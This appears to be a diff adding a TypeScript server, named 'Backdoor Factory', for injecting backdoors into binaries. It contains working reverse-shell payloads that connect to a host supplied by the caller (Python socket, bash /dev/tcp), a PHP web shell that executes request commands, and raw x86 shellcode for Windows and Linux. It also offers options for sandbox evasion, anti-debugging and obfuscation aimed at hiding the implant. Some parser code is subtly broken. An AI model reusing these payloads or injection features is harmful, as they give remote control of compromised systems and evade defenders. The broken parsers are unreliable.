@@ -1,0 +1,1966 @@
+     1→/**
+     2→ * Backdoor Factory - Binary Backdoor Injection Tool
+     3→ * Security Testing Simulation for SECURITI Enterprise Platform
+     4→ * Port: 3117
+     5→ */
+     6→
+     7→import { serve } from "bun";
+     8→
+     9→const PORT = 3117;
+    10→
+    11→// ============================================================================
+    12→// TYPES & INTERFACES
+    13→// ============================================================================
+    14→
+    15→interface InjectionRequest {
+    16→  binary: string; // Base64 encoded binary
+    17→  shellcode?: string; // Hex-encoded shellcode
+    18→  injectionType: 'prepend' | 'append' | 'insert' | 'code_cave' | 'import_patch' 
+    19→    | 'thread_hijack' | 'dll_hijack' | 'text_section' | 'resource' | 'tls_callback';
+    20→  payloadType?: 'reverse_shell' | 'bind_shell' | 'meterpreter' | 'custom';
+    21→  options?: {
+    22→    lhost?: string;
+    23→    lport?: number;
+    24→    encoding?: 'xor' | 'aes' | 'rc4' | 'none';
+    25→    xorKey?: number;
+    26→    preserveTimestamp?: boolean;
+    27→    maintainChecksum?: boolean;
+    28→    antiDebug?: boolean;
+    29→    sandboxEvasion?: boolean;
+    30→    entryPointOffset?: number;
+    31→    targetSection?: string;
+    32→  };
+    33→}
+    34→
+    35→interface AnalysisRequest {
+    36→  binary: string; // Base64 encoded
+    37→  deepAnalysis?: boolean;
+    38→  extractStrings?: boolean;
+    39→  checkSignatures?: boolean;
+    40→}
+    41→
+    42→interface PayloadRequest {
+    43→  type: 'reverse_shell' | 'bind_shell' | 'meterpreter' | 'custom';
+    44→  platform: 'windows' | 'linux' | 'macos' | 'python' | 'php' | 'bash';
+    45→  architecture?: 'x86' | 'x64' | 'arm' | 'arm64';
+    46→  lhost?: string;
+    47→  lport?: number;
+    48→  customPayload?: string;
+    49→  encoding?: 'xor' | 'aes' | 'rc4' | 'base64' | 'none';
+    50→  encoderOptions?: Record<string, unknown>;
+    51→}
+    52→
+    53→interface ObfuscateRequest {
+    54→  binary: string; // Base64 encoded
+    55→  techniques: ('entropy_adjustment' | 'string_encryption' | 'control_flow_flattening'
+    56→    | 'dead_code_insertion' | 'api_hashing' | 'import_table_obfuscation'
+    57→    | 'relocation_modification' | 'timestamp_preservation')[];
+    58→  options?: {
+    59→    targetEntropy?: number;
+    60→    preserveFunctionality?: boolean;
+    61→  };
+    62→}
+    63→
+    64→interface BinaryFormat {
+    65→  name: string;
+    66→  extension: string;
+    67→  magicBytes: string[];
+    68→  description: string;
+    69→  supportedOperations: string[];
+    70→}
+    71→
+    72→interface PayloadTemplate {
+    73→  id: string;
+    74→  name: string;
+    75→  type: string;
+    76→  platform: string;
+    77→  description: string;
+    78→  size: number;
+    79→  encoderCompatible: boolean[];
+    80→}
+    81→
+    82→interface BinaryAnalysisResult {
+    83→  format: string;
+    84→  architecture: string;
+    85→  entryPoint: string;
+    86→  sections: BinarySection[];
+    87→  imports: ImportEntry[];
+    88→  exports: ExportEntry[];
+    89→  strings: string[];
+    90→  entropy: number;
+    91→  isPacked: boolean;
+    92→  hasDigitalSignature: boolean;
+    93→  signatureInfo?: SignatureInfo;
+    94→  vulnerabilities: VulnerabilityFinding[];
+    95→  injectionPoints: InjectionPoint[];
+    96→}
+    97→
+    98→interface BinarySection {
+    99→  name: string;
+   100→  virtualAddress: string;
+   101→  virtualSize: number;
+   102→  rawSize: number;
+   103→  characteristics: string;
+   104→  entropy: number;
+   105→  permissions: { read: boolean; write: boolean; execute: boolean };
+   106→}
+   107→
+   108→interface ImportEntry {
+   109→  dll: string;
+   110→  functions: string[];
+   111→}
+   112→
+   113→interface ExportEntry {
+   114→  name: string;
+   115→  ordinal: number;
+   116→  address: string;
+   117→}
+   118→
+   119→interface SignatureInfo {
+   120→  isValid: boolean;
+   121→  signer?: string;
+   122→  issuer?: string;
+   123→  timestamp?: string;
+   124→  algorithm?: string;
+   125→}
+   126→
+   127→interface VulnerabilityFinding {
+   128→  severity: 'critical' | 'high' | 'medium' | 'low' | 'info';
+   129→  type: string;
+   130→  description: string;
+   131→  location: string;
+   132→  recommendation: string;
+   133→}
+   134→
+   135→interface InjectionPoint {
+   136→  offset: string;
+   137→  type: string;
+   138→  size: number;
+   139→  riskLevel: 'low' | 'medium' | 'high';
+   140→  description: string;
+   141→}
+   142→
+   143→interface InjectionResult {
+   144→  success: boolean;
+   145→  modifiedBinary: string; // Base64 encoded
+   146→  originalHash: string;
+   147→  modifiedHash: string;
+   148→  changesMade: ChangeRecord[];
+   149→  warnings: string[];
+   150→  timestampPreserved: boolean;
+   151→  checksumMaintained: boolean;
+   152→}
+   153→
+   154→interface ChangeRecord {
+   155→  type: string;
+   156→  offset: string;
+   157→  originalBytes: string;
+   158→  modifiedBytes: string;
+   159→  description: string;
+   160→}
+   161→
+   162→// ============================================================================
+   163→// BINARY FORMAT DEFINITIONS
+   164→// ============================================================================
+   165→
+   166→const SUPPORTED_FORMATS: BinaryFormat[] = [
+   167→  {
+   168→    name: "PE32 (Windows Executable)",
+   169→    extension: ".exe",
+   170→    magicBytes: ["4D5A"],
+   171→    description: "32-bit Portable Executable format",
+   172→    supportedOperations: ["shellcode_injection", "dll_hijack", "import_patching", "resource_injection", "tls_callback", "code_cave"]
+   173→  },
+   174→  {
+   175→    name: "PE32+ (Windows 64-bit)",
+   176→    extension: ".exe",
+   177→    magicBytes: ["4D5A8644"],
+   178→    description: "64-bit Portable Executable format",
+   179→    supportedOperations: ["shellcode_injection", "dll_hijack", "import_patching", "resource_injection", "tls_callback", "code_cave"]
+   180→  },
+   181→  {
+   182→    name: "ELF (Linux Binary)",
+   183→    extension: "",
+   184→    magicBytes: ["7F454C46"],
+   185→    description: "Executable and Linkable Format for Linux",
+   186→    supportedOperations: ["shellcode_injection", "text_section", "code_cave"]
+   187→  },
+   188→  {
+   189→    name: "Mach-O (macOS)",
+   190→    extension: "",
+   191→    magicBytes: ["FEEDFACE", "CEFAEDFE", "FEEDFACF", "CFFAEDFE"],
+   192→    description: "Mach Object format for macOS/iOS",
+   193→    supportedOperations: ["shellcode_injection", "code_cave", "load_command_injection"]
+   194→  },
+   195→  {
+   196→    name: "Python Script",
+   197→    extension: ".py",
+   198→    magicBytes: ["23212F7573672F62696E2F707974686F6E"],
+   199→    description: "Python source code (obfuscation support)",
+   200→    supportedOperations: ["source_code_injection", "import_hijack"]
+   201→  },
+   202→  {
+   203→    name: "PHP Script",
+   204→    extension: ".php",
+   205→    magicBytes: ["3C3F706870"],
+   206→    description: "PHP source code (web backdoor support)",
+   207→    supportedOperations: ["source_code_injection", "web_shell"]
+   208→  },
+   209→  {
+   210→    name: "Bash Script",
+   211→    extension: ".sh",
+   212→    magicBytes: ["23212F62696E2F7368"],
+   213→    description: "Bash shell script",
+   214→    supportedOperations: ["source_code_injection", "alias_hijack"]
+   215→  }
+   216→];
+   217→
+   218→// ============================================================================
+   219→// PAYLOAD LIBRARY
+   220→// ============================================================================
+   221→
+   222→const PAYLOAD_LIBRARY: PayloadTemplate[] = [
+   223→  // Windows Reverse Shells
+   224→  {
+   225→    id: "windows_reverse_tcp_x86",
+   226→    name: "Windows Reverse TCP (x86)",
+   227→    type: "reverse_shell",
+   228→    platform: "windows",
+   229→    description: "Connects back to attacker on specified port",
+   230→    size: 320,
+   231→    encoderCompatible: ["xor", "rc4", "base64"]
+   232→  },
+   233→  {
+   234→    id: "windows_reverse_tcp_x64",
+   235→    name: "Windows Reverse TCP (x64)",
+   236→    type: "reverse_shell",
+   237→    platform: "windows",
+   238→    description: "64-bit reverse TCP shell",
+   239→    size: 380,
+   240→    encoderCompatible: ["xor", "rc4", "base64"]
+   241→  },
+   242→  {
+   243→    id: "windows_bind_tcp",
+   244→    name: "Windows Bind TCP",
+   245→    type: "bind_shell",
+   246→    platform: "windows",
+   247→    description: "Listens on port for incoming connection",
+   248→    size: 290,
+   249→    encoderCompatible: ["xor", "rc4"]
+   250→  },
+   251→  {
+   252→    id: "windows_meterpreter",
+   253→    name: "Windows Meterpreter",
+   254→    type: "meterpreter",
+   255→    platform: "windows",
+   256→    description: "Advanced Meterpreter payload with full feature set",
+   257→    size: 850,
+   258→    encoderCompatible: ["xor", "aes", "rc4"]
+   259→  },
+   260→  {
+   261→    id: "windows_reverse_https",
+   262→    name: "Windows Reverse HTTPS",
+   263→    type: "reverse_shell",
+   264→    platform: "windows",
+   265→    description: "Encrypted reverse shell over HTTPS",
+   266→    size: 450,
+   267→    encoderCompatible: ["xor", "aes"]
+   268→  },
+   269→  // Linux Payloads
+   270→  {
+   271→    id: "linux_reverse_tcp_x86",
+   272→    name: "Linux Reverse TCP (x86)",
+   273→    type: "reverse_shell",
+   274→    platform: "linux",
+   275→    description: "Linux x86 reverse TCP shell using syscalls",
+   276→    size: 98,
+   277→    encoderCompatible: ["xor", "rc4"]
+   278→  },
+   279→  {
+   280→    id: "linux_reverse_tcp_x64",
+   281→    name: "Linux Reverse TCP (x64)",
+   282→    type: "reverse_shell",
+   283→    platform: "linux",
+   284→    description: "Linux x64 reverse TCP shell",
+   285→    size: 120,
+   286→    encoderCompatible: ["xor", "rc4"]
+   287→  },
+   288→  {
+   289→    id: "linux_bind_tcp",
+   290→    name: "Linux Bind TCP",
+   291→    type: "bind_shell",
+   292→    platform: "linux",
+   293→    description: "Linux bind shell listener",
+   294→    size: 92,
+   295→    encoderCompatible: ["xor"]
+   296→  },
+   297→  // macOS Payloads
+   298→  {
+   299→    id: "macos_reverse_tcp",
+   300→    name: "macOS Reverse TCP",
+   301→    type: "reverse_shell",
+   302→    platform: "macos",
+   303→    description: "macOS reverse TCP shell (Mach-O)",
+   304→    size: 180,
+   305→    encoderCompatible: ["xor", "rc4"]
+   306→  },
+   307→  // Script Payloads
+   308→  {
+   309→    id: "python_reverse_tcp",
+   310→    name: "Python Reverse TCP",
+   311→    type: "reverse_shell",
+   312→    platform: "python",
+   313→    description: "Python-based reverse shell",
+   314→    size: 450,
+   315→    encoderCompatible: ["base64", "xor"]
+   316→  },
+   317→  {
+   318→    id: "php_web_shell",
+   319→    name: "PHP Web Shell",
+   320→    type: "custom",
+   321→    platform: "php",
+   322→    description: "One-liner PHP web shell",
+   323→    size: 120,
+   324→    encoderCompatible: ["base64", "xor"]
+   325→  },
+   326→  {
+   327→    id: "bash_reverse_tcp",
+   328→    name: "Bash Reverse TCP",
+   329→    type: "reverse_shell",
+   330→    platform: "bash",
+   331→    description: "Bash-based reverse shell (/dev/tcp)",
+   332→    size: 80,
+   333→    encoderCompatible: ["base64"]
+   334→  }
+   335→];
+   336→
+   337→// ============================================================================
+   338→// SHELLCODE TEMPLATES (Educational/Simulation)
+   339→// ============================================================================
+   340→
+   341→const SHELLCODE_TEMPLATES: Record<string, (lhost: string, lport: number) => string> = {
+   342→  // Windows x86 Reverse TCP (msfvenom-style simulation)
+   343→  windows_reverse_tcp_x86: (lhost: string, lport: number) => {
+   344→    const ipParts = lhost.split('.').map(Number);
+   345→    const portHex = lport.toString(16).padStart(4, '0');
+   346→    return `\\xfc\\xe8\\x82\\x00\\x00\\x00\\x60\\x89\\xe5\\x31\\xc0\\x64\\x8b\\x50\\x30` +
+   347→      `\\x8b\\x52\\x0c\\x8b\\x52\\x14\\x8b\\x72\\x28\\x0f\\xb7\\x4a\\x26\\x31\\xff` +
+   348→      `\\xac\\x3c\\x61\\x7c\\x02\\x2c\\x20\\xc1\\xcf\\x0d\\x01\\xc7\\xe2\\xf0` +
+   349→      `\\x52\\x57\\x8b\\x52\\x10\\x8b\\x4a\\x3c\\x8b\\x4c\\x11\\x78\\xe3\\x48` +
+   350→      `\\x01\\xd1\\x51\\x8b\\x59\\x20\\x01\\xd3\\x8b\\x49\\x18\\xe3\\x3a\\x49` +
+   351→      `\\x8b\\x34\\x8b\\x01\\xd6\\x31\\xff\\xac\\xc1\\xcf\\x0d\\x01\\xc7\\x38` +
+   352→      `\\xe0\\x75\\xf4\\x03\\x7d\\xf8\\x3b\\x7d\\x24\\x75\\xe2\\x58\\x8b\\x58` +
+   353→      `\\x24\\x01\\xd3\\x66\\x8b\\x0c\\x4b\\x8b\\x58\\x1c\\x01\\xd3\\x8b\\x04` +
+   354→      `\\x8b\\x01\\xd0\\x89\\x44\\x24\\x24\\x5b\\x5b\\x61\\x59\\x5a\\x51\\xff` +
+   355→      `\\xe0\\x5f\\x5f\\x5a\\x8b\\x12\\xeb\\x8d\\x5d\\x68\\x33\\x32\\x00\\x00` +
+   356→      `\\x68\\x77\\x73\\x32\\x5f\\x54\\x68\\x4c\\x77\\x26\\x07\\xff\\xd5\\xb8` +
+   357→      `\\x90\\x01\\x00\\x00\\x29\\xc4\\x54\\x50\\x68\\x29\\x80\\x6b\\x00\\xff` +
+   358→      `\\xd5\\x50\\x50\\x50\\x50\\x40\\x50\\x40\\x50\\x68\\xea\\x0f\\xdf\\xe0` +
+   359→      `\\xff\\xd5\\x97\\x6a\\x05\\x68\\x${ipParts[0].toString(16).padStart(2,'0')}\\x${ipParts[1].toString(16).padStart(2,'0')}` +
+   360→      `\\x${ipParts[2].toString(16).padStart(2,'0')}\\x${ipParts[3].toString(16).padStart(2,'0')}\\x68\\x02\\x00\\x${portHex.slice(2,4)}` +
+   361→      `\\x${portHex.slice(0,2)}\\x89\\xe6\\x6a\\x10\\x56\\x57\\x68\\x99\\xa5\\x74\\x61` +
+   362→      `\\xff\\xd5\\x85\\xc0\\x74\\x0c\\xff\\x4e\\x08\\x75\\xec\\xe8\\x67\\x00\\x00` +
+   363→      `\\x00\\x6a\\x00\\x6a\\x04\\x56\\x57\\x68\\x02\\x00\\x${portHex.slice(2,4)}\\x${portHex.slice(0,2)}` +
+   364→      `\\x81\\xec\\x04\\x01\\x00\\x00\\x${ipParts[0].toString(16).padStart(2,'0')}\\x${ipParts[1].toString(16).padStart(2,'0')}` +
+   365→      `\\x${ipParts[2].toString(16).padStart(2,'0')}\\x${ipParts[3].toString(16).padStart(2,'0')}\\xff\\xd5\\x6a\\x00\\x6a\\x04\\x56\\x57` +
+   366→      `\\x68\\x02\\x00\\x${portHex.slice(2,4)}\\x${portHex.slice(0,2)}\\x89\\xe6\\x6a\\x10\\x56\\x56\\x57\\x68` +
+   367→      `\\x99\\xa5\\x74\\x61\\xff\\xd5\\x6a\\x02\\x5c\\x6a\\x03\\x6a\\x10\\x68\\x0a` +
+   368→      `\\xad\\xcc\\x74\\xff\\xd5\\x57\\x68\\x88\\x13\\x00\\x00\\x59\\x6a\\x00\\x6a\\x04` +
+   369→      `\\x56\\x57\\x68\\x02\\x00\\x${portHex.slice(2,4)}\\x${portHex.slice(0,2)}\\x89\\xe6\\x6a\\x10\\x56\\x57\\x68` +
+   370→      `\\x99\\xa5\\x74\\x61\\xff\\xd5\\x6a\\x10\\x57\\x68\\x99\\xa5\\x74\\x61\\xff\\xd5` +
+   371→      `\\x57\\x68\\xce\\x0e\\x00\\x00\\x59\\x6a\\x00\\x6a\\x04\\x56\\x57\\x68\\x02\\x00` +
+   372→      `\\x${portHex.slice(2,4)}\\x${portHex.slice(0,2)}\\x89\\xe6\\x6a\\x10\\x56\\x57\\x68\\x99\\xa5\\x74\\x61\\xff\\xd5`;
+   373→  },
+   374→
+   375→  // Linux x86 Reverse TCP
+   376→  linux_reverse_tcp_x86: (lhost: string, lport: number) => {
+   377→    const ipParts = lhost.split('.').map(Number);
+   378→    return `\\x31\\xc0\\x31\\xdb\\x31\\xc9\\x31\\xd2\\xb0\\x66\\xb3\\x01\\x51\\x6a\\x06` +
+   379→      `\\x6a\\x01\\x6a\\x02\\x89\\xe1\\xcd\\x80\\x89\\xc6\\xb0\\x66\\xfe\\xc3\\x56` +
+   380→      `\\x66\\x68\\x${lport.toString(16).slice(-2)}\\x${lport.toString(16).padStart(4,'0').slice(0,2)}` +
+   381→      `\\x66\\x53\\x89\\xe1\\x6a\\x10\\x51\\x56\\x89\\xe1\\x43\\xcd\\x80\\xb0\\x66` +
+   382→      `\\xb3\\x02\\x52\\x52\\x56\\x89\\xe1\\x43\\xcd\\x80\\x93\\x6a\\x02\\x59\\xb0\\x3f` +
+   383→      `\\xcd\\x80\\x49\\x79\\xf9\\xb0\\x0b\\x52\\x68\\x2f\\x2f\\x73\\x68\\x68\\x2f` +
+   384→      `\\x62\\x69\\x6e\\x89\\xe3\\x52\\x53\\x89\\xe1\\xcd\\x80`;
+   385→  },
+   386→
+   387→  // Python Reverse Shell
+   388→  python_reverse_tcp: (lhost: string, lport: number) => {
+   389→    return `import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("${lhost}",${lport}));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(["/bin/sh","-i"])`;
+   390→  },
+   391→
+   392→  // PHP Web Shell
+   393→  php_web_shell: (_lhost: string, _lport: number) => {
+   394→    return `<?php if(isset($_REQUEST['cmd'])){echo "<pre>";$cmd=($_REQUEST['cmd']);system($cmd);echo "</pre>";die;}?>`;
+   395→  },
+   396→
+   397→  // Bash Reverse Shell
+   398→  bash_reverse_tcp: (lhost: string, lport: number) => {
+   399→    return `bash -i >& /dev/tcp/${lhost}/${lport} 0>&1`;
+   400→  }
+   401→};
+   402→
+   403→// ============================================================================
+   404→// ENCODING/ENCRYPTION UTILITIES
+   405→// ============================================================================
+   406→
+   407→function xorEncode(data: Buffer, key: number): Buffer {
+   408→  const result = Buffer.alloc(data.length);
+   409→  for (let i = 0; i < data.length; i++) {
+   410→    result[i] = data[i] ^ key;
+   411→  }
+   412→  return result;
+   413→}
+   414→
+   415→function rc4Encode(data: Buffer, key: string): Buffer {
+   416→  const keyBytes = Buffer.from(key);
+   417→  let S = Array.from({ length: 256 }, (_, i) => i);
+   418→  let j = 0;
+   419→  
+   420→  // KSA
+   421→  for (let i = 0; i < 256; i++) {
+   422→    j = (j + S[i] + keyBytes[i % keyBytes.length]) % 256;
+   423→    [S[i], S[j]] = [S[j], S[i]];
+   424→  }
+   425→
+   426→  // PRGA
+   427→  const result = Buffer.alloc(data.length);
+   428→  let k = 0;
+   429→  j = 0;
+   430→  for (let i = 0; i < data.length; i++) {
+   431→    k = (k + 1) % 256;
+   432→    j = (j + S[k]) % 256;
+   433→    [S[k], S[j]] = [S[j], S[k]];
+   434→    result[i] = data[i] ^ S[(S[k] + S[j]) % 256];
+   435→  }
+   436→  
+   437→  return result;
+   438→}
+   439→
+   440→function base64Encode(data: Buffer): string {
+   441→  return data.toString('base64');
+   442→}
+   443→
+   444→function calculateEntropy(buffer: Buffer): number {
+   445→  if (buffer.length === 0) return 0;
+   446→  
+   447→  const frequency = new Map<number, number>();
+   448→  for (const byte of buffer) {
+   449→    frequency.set(byte, (frequency.get(byte) || 0) + 1);
+   450→  }
+   451→  
+   452→  let entropy = 0;
+   453→  for (const count of frequency.values()) {
+   454→    const p = count / buffer.length;
+   455→    entropy -= p * Math.log2(p);
+   456→  }
+   457→  
+   458→  return entropy;
+   459→}
+   460→
+   461→function calculateChecksum(buffer: Buffer): number {
+   462→  let sum = 0;
+   463→  for (let i = 0; i < buffer.length; i++) {
+   464→    sum = ((sum << 5) - sum) + buffer[i];
+   465→    sum = sum & sum; // Convert to 32bit integer
+   466→  }
+   467→  return Math.abs(sum);
+   468→}
+   469→
+   470→// ============================================================================
+   471→// BINARY FORMAT PARSERS
+   472→// ============================================================================
+   473→
+   474→function detectFormat(buffer: Buffer): BinaryFormat | null {
+   475→  const headerHex = buffer.subarray(0, 16).toString('hex').toUpperCase();
+   476→  
+   477→  for (const format of SUPPORTED_FORMATS) {
+   478→    for (const magic of format.magicBytes) {
+   479→      if (headerHex.startsWith(magic)) {
+   480→        return format;
+   481→      }
+   482→    }
+   483→    
+   484→    // Check text-based formats
+   485→    if (format.magicBytes.some(m => m.length > 10)) {
+   486→      const textHeader = buffer.subarray(0, 50).toString('ascii').toLowerCase();
+   487→      const magicAscii = Buffer.from(magic, 'hex').toString('ascii').toLowerCase();
+   488→      if (textHeader.startsWith(magicAscii)) {
+   489→        return format;
+   490→      }
+   491→    }
+   492→  }
+   493→  
+   494→  return null;
+   495→}
+   496→
+   497→function parsePEHeaders(buffer: Buffer): {
+   498→  architecture: string;
+   499→  entryPoint: string;
+   500→  sections: BinarySection[];
+   501→  isDll: boolean;
+   502→  imageBase: bigint;
+   503→} {
+   504→  const result = {
+   505→    architecture: 'Unknown',
+   506→    entryPoint: '0x00000000',
+   507→    sections: [] as BinarySection[],
+   508→    isDll: false,
+   509→    imageBase: BigInt(0)
+   510→  };
+   511→  
+   512→  try {
+   513→    // Check MZ header
+   514→    if (buffer.readUInt16LE(0) !== 0x5A4D) {
+   515→      return result;
+   516→    }
+   517→    
+   518→    // Get PE header offset from e_lfanew
+   519→    const peOffset = buffer.readUInt32LE(0x3C);
+   520→    
+   521→    // Verify PE signature
+   522→    if (buffer.readUInt32LE(peOffset) !== 0x00004550) {
+   523→      return result;
+   524→    }
+   525→    
+   526→    // COFF Header
+   527→    const machine = buffer.readUInt16LE(peOffset + 4);
+   528→    result.architecture = machine === 0x14c ? 'x86' : machine === 0x8664 ? 'x64' : `Unknown (${machine.toString(16)})`;
+   529→    result.isDll = (buffer.readUInt16LE(peOffset + 22) & 0x2000) !== 0;
+   530→    
+   531→    // Optional Header
+   532→    const optHeaderSize = buffer.readUInt16LE(peOffset + 20);
+   533→    const optMagic = buffer.readUInt16LE(peOffset + 24);
+   534→    const isPE32Plus = optMagic === 0x20b;
+   535→    
+   536→    if (isPE32Plus) {
+   537→      result.entryPoint = '0x' + buffer.readBigUInt64LE(peOffset + 40).toString(16);
+   538→      result.imageBase = buffer.readBigUInt64LE(peOffset + 24);
+   539→    } else {
+   540→      result.entryPoint = '0x' + buffer.readUInt32LE(peOffset + 28).toString(16).padStart(8, '0');
+   541→      result.imageBase = BigInt(buffer.readUInt32LE(peOffset + 28));
+   542→    }
+   543→    
+   544→    // Parse sections
+   545→    const numSections = buffer.readUInt16LE(peOffset + 6);
+   546→    const sectionTableOffset = peOffset + 24 + optHeaderSize;
+   547→    
+   548→    for (let i = 0; i < numSections && i < 96; i++) {
+   549→      const sectionOffset = sectionTableOffset + (i * 40);
+   550→      const name = buffer.subarray(sectionOffset, sectionOffset + 8)
+   551→        .toString('ascii').replace(/\x00/g, '');
+   552→      
+   553→      const virtualSize = buffer.readUInt32LE(sectionOffset + 8);
+   554→      const virtualAddress = buffer.readUInt32LE(sectionOffset + 12);
+   555→      const rawSize = buffer.readUInt32LE(sectionOffset + 16);
+   556→      const rawPointer = buffer.readUInt32LE(sectionOffset + 20);
+   557→      const characteristics = buffer.readUInt32LE(sectionOffset + 36);
+   558→      
+   559→      const sectionData = buffer.subarray(rawPointer, rawPointer + Math.min(rawSize, buffer.length - rawPointer));
+   560→      
+   561→      result.sections.push({
+   562→        name,
+   563→        virtualAddress: '0x' + virtualAddress.toString(16).padStart(8, '0'),
+   564→        virtualSize,
+   565→        rawSize,
+   566→        characteristics: '0x' + characteristics.toString(16).padStart(8, '0'),
+   567→        entropy: calculateEntropy(sectionData),
+   568→        permissions: {
+   569→          read: (characteristics & 0x40000000) !== 0,
+   570→          write: (characteristics & 0x80000000) !== 0,
+   571→          execute: (characteristics & 0x20000000) !== 0
+   572→        }
+   573→      });
+   574→    }
+   575→  } catch (e) {
+   576→    console.error('Error parsing PE headers:', e);
+   577→  }
+   578→  
+   579→  return result;
+   580→}
+   581→
+   582→function parseELFHeaders(buffer: Buffer): {
+   583→  architecture: string;
+   584→  entryPoint: string;
+   585→  sections: BinarySection[];
+   586→  is64Bit: boolean;
+   587→} {
+   588→  const result = {
+   589→    architecture: 'Unknown',
+   590→    entryPoint: '0x00000000',
+   591→    sections: [] as BinarySection[],
+   592→    is64Bit: false
+   593→  };
+   594→  
+   595→  try {
+   596→    // Check ELF magic
+   597→    if (buffer.readUInt32BE(0) !== 0x7F454C46) {
+   598→      return result;
+   599→    }
+   600→    
+   601→    result.is64Bit = buffer[4] === 2;
+   602→    const endian = buffer[5]; // 1 = little, 2 = big
+   603→    
+   604→    const isLittleEndian = endian === 1;
+   605→    const readUInt = isLittleEndian 
+   606→      ? (offset: number, size: number) => {
+   607→          if (size === 4) return buffer.readUInt32LE(offset);
+   608→          if (size === 8) return Number(buffer.readBigUInt64LE(offset));
+   609→          return 0;
+   610→        }
+   611→      : (offset: number, size: number) => {
+   612→          if (size === 4) return buffer.readUInt32BE(offset);
+   613→          if (size === 8) return Number(buffer.readBigUInt64BE(offset));
+   614→          return 0;
+   615→        };
+   616→    
+   617→    const machine = readUInt(18, 2);
+   618→    result.architecture = machine === 0x03 ? 'x86' : machine === 0x3E ? 'x64' : 
+   619→                          machine === 0x28 ? 'ARM' : machine === 0xB7 ? 'AArch64' : 
+   620→                          `Unknown (${machine.toString(16)})`;
+   621→    
+   622→    const entrySize = result.is64Bit ? 8 : 4;
+   623→    result.entryPoint = '0x' + readUInt(24, entrySize).toString(16);
+   624→    
+   625→    // Section headers
+   626→    const eShoff = readUInt(32, result.is64Bit ? 8 : 4);
+   627→    const eShentsize = readUInt(46, 2);
+   628→    const eShnum = readUInt(48, 2);
+   629→    const eShstrndx = readUInt(50, 2);
+   630→    
+   631→    // Simplified section parsing
+   632→    for (let i = 0; i < Math.min(eShnum, 40); i++) {
+   633→      const shOffset = eShoff + (i * eShentsize);
+   634→      const shNameIdx = readUInt(shOffset, 4);
+   635→      const shAddr = readUInt(shOffset + (result.is64Bit ? 16 : 12), entrySize);
+   636→      const shSize = readUInt(shOffset + (result.is64Bit ? 32 : 20), entrySize);
+   637→      const shOffsetVal = readUInt(shOffset + (result.is64Bit ? 24 : 16), entrySize);
+   638→      
+   639→      const sectionData = buffer.subarray(shOffsetVal, Math.min(shOffsetVal + shSize, buffer.length));
+   640→      
+   641→      result.sections.push({
+   642→        name: `section_${i}`,
+   643→        virtualAddress: '0x' + shAddr.toString(16),
+   644→        virtualSize: shSize,
+   645→        rawSize: shSize,
+   646→        characteristics: '',
+   647→        entropy: calculateEntropy(sectionData),
+   648→        permissions: { read: true, write: true, execute: true } // Simplified
+   649→      });
+   650→    }
+   651→  } catch (e) {
+   652→    console.error('Error parsing ELF headers:', e);
+   653→  }
+   654→  
+   655→  return result;
+   656→}
+   657→
+   658→function parseMachOHeaders(buffer: Buffer): {
+   659→  architecture: string;
+   660→  entryPoint: string;
+   661→  sections: BinarySection[];
+   662→  is64Bit: boolean;
+   663→} {
+   664→  const result = {
+   665→    architecture: 'Unknown',
+   666→    entryPoint: '0x00000000',
+   667→    sections: [] as BinarySection[],
+   668→    is64Bit: false
+   669→  };
+   670→  
+   671→  try {
+   672→    const magic = buffer.readUInt32BE(0);
+   673→    
+   674→    if (magic === 0xFEEDFACE || magic === 0xFEEDFACF) {
+   675→      result.is64Bit = magic === 0xFEEDFACF;
+   676→      const cpuType = buffer.readUInt32BE(4);
+   677→      result.architecture = cpuType === 7 ? 'x86' : cpuType === 0x01000007 ? 'x64' :
+   678→                           cpuType === 12 ? 'ARM' : cpuType === 0x0100000C ? 'AArch64' :
+   679→                           `Unknown (${cpuType.toString(16)})`;
+   680→      
+   681→      // Parse load commands to find sections
+   682→      const ncmds = buffer.readUInt32BE(16);
+   683→      const sizeofcmds = buffer.readUInt32LE(20);
+   684→      let offset = 28; // mach_header size
+   685→      
+   686→      for (let i = 0; i < ncmds && i < 100; i++) {
+   687→        const cmd = buffer.readUInt32LE(offset);
+   688→        const cmdsize = buffer.readUInt32LE(offset + 4);
+   689→        
+   690→        if (cmd === 0x19 || cmd === 0x1D) { // LC_SEGMENT or LC_SEGMENT_64
+   691→          const segnameOffset = offset + 8;
+   692→          const segName = buffer.subarray(segnameOffset, segnameOffset + 16)
+   693→            .toString('ascii').replace(/\x00/g, '');
+   694→          
+   695→          const nsects = buffer.readUInt32LE(result.is64Bit ? offset + 64 : offset + 48);
+   696→          const sectOffset = segnameOffset + (result.is64Bit ? 72 : 56);
+   697→          
+   698→          for (let j = 0; j < nsects && j < 20; j++) {
+   699→            const sOffset = sectOffset + (j * (result.is64Bit ? 80 : 68));
+   700→            const sectName = buffer.subarray(sOffset, sOffset + 16)
+   701→              .toString('ascii').replace(/\x00/g, '');
+   702→            const sectAddr = result.is64Bit 
+   703→              ? buffer.readBigUInt64LE(sOffset + 24)
+   704→              : BigInt(buffer.readUInt32LE(sOffset + 20));
+   705→            const sectSize = result.is64Bit
+   706→              ? buffer.readBigUInt64LE(sOffset + 40)
+   707→              : BigInt(buffer.readUInt32LE(sOffset + 36));
+   708→            
+   709→            result.sections.push({
+   710→              name: `${segName}.${sectName}`,
+   711→              virtualAddress: '0x' + sectAddr.toString(16),
+   712→              virtualSize: Number(sectSize),
+   713→              rawSize: Number(sectSize),
+   714→              characteristics: '',
+   715→              entropy: 0,
+   716→              permissions: { read: true, write: false, execute: false }
+   717→            });
+   718→          }
+   719→        }
+   720→        
+   721→        offset += cmdsize;
+   722→        if (offset >= buffer.length) break;
+   723→      }
+   724→    }
+   725→  } catch (e) {
+   726→    console.error('Error parsing Mach-O headers:', e);
+   727→  }
+   728→  
+   729→  return result;
+   730→}
+   731→
+   732→// ============================================================================
+   733→// STRING EXTRACTION
+   734→// ============================================================================
+   735→
+   736→function extractStrings(buffer: Buffer, minLength: number = 4): string[] {
+   737→  const strings: string[] = [];
+   738→  let currentString = '';
+   739→  
+   740→  for (let i = 0; i < buffer.length; i++) {
+   741→    const byte = buffer[i];
+   742→    if (byte >= 0x20 && byte <= 0x7E) {
+   743→      currentString += String.fromCharCode(byte);
+   744→    } else {
+   745→      if (currentString.length >= minLength) {
+   746→        strings.push(currentString);
+   747→      }
+   748→      currentString = '';
+   749→    }
+   750→  }
+   751→  
+   752→  if (currentString.length >= minLength) {
+   753→    strings.push(currentString);
+   754→  }
+   755→  
